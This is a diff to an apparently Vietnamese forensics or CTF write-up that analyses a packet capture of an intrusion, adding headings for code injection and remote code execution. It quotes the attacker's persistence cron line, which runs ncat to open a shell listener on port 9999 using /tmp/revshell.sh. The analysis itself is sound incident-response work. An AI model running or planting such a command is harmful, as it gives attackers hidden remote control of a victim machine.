@@ -4,13 +4,15 @@
 
 <img width="1237" height="317" alt="image" src="https://github.com/user-attachments/assets/91482139-7a99-4b5b-a39f-18453c043cf7" />
 
-Bài toán cấp các artifact trên máy nạn nhân
+Bài toán cấp các artifacts trên máy nạn nhân
 
 <img width="771" height="101" alt="image" src="https://github.com/user-attachments/assets/1cf092a6-db3d-4b4c-bb03-779c3b4ebe6b" />
 
-Mở `capture.pcapng`, cần quan tâm tới conversation giữa 2 IP `10.0.2.2` và `10.0.2.15` vì có dấu hiệu truyền lượng data qua lại cao bất thường
+Mở `capture.pcapng`, cần quan tâm tới conversation giữa 2 IP `10.0.2.2` và `10.0.2.15` vì có dấu hiệu truyền lượng data qua lại cao bất thường.
 
 <img width="1086" height="160" alt="image" src="https://github.com/user-attachments/assets/6ec391a4-e432-46fb-86e4-95bc26749f3a" />
+
+# Code injection
 
 Tại gói tin thứ 6 và 37 có HTTP POST request cần kiểm tra, lần lượt thuộc TCP stream 0 và 2
 
@@ -24,9 +26,11 @@ Vì `KEY="$(printf "helloguysitsmehorsehorse" | md5sum | awk '{print $1}')"` (d�
 <img width="959" height="819" alt="image" src="https://github.com/user-attachments/assets/61437401-986e-4e0c-a55f-62cb5574d407" />
 
 Tại TCP stream 2, `* * * * * /usr/bin/chmod +x /tmp/revshell.sh && /usr/bin/ncat -k -l 9999 -e /tmp/revshell.sh > /dev/null 2>&1`, attacker thực thi lệnh
-trên để duy trì sự kết nối với máy nạn nhân một cách lén lút, âm thầm.
+trên để thiết lập và duy trì sự kết nối tới TCP port 9999 của máy nạn nhân, tự nhận các payload (input) từ attacker và gửi output trả về máy attacker một cách âm thầm.
 
-Từ TCP stream thứ 4 trở đi, có dấu hiệu của tấn công RCE (remote control execute), chứa payloads.
+## Remote code execution
+
+Từ TCP stream thứ 4 trở đi, có dấu hiệu của tấn công RCE (remote code execution), chứa payloads. Bởi vì attacker (`10.0.2.2`) kết nối tới port 9999 của nạn nhân.
 
 <img width="1866" height="596" alt="image" src="https://github.com/user-attachments/assets/3e1f3b86-da4d-443b-96bb-4b3da7232423" />
 
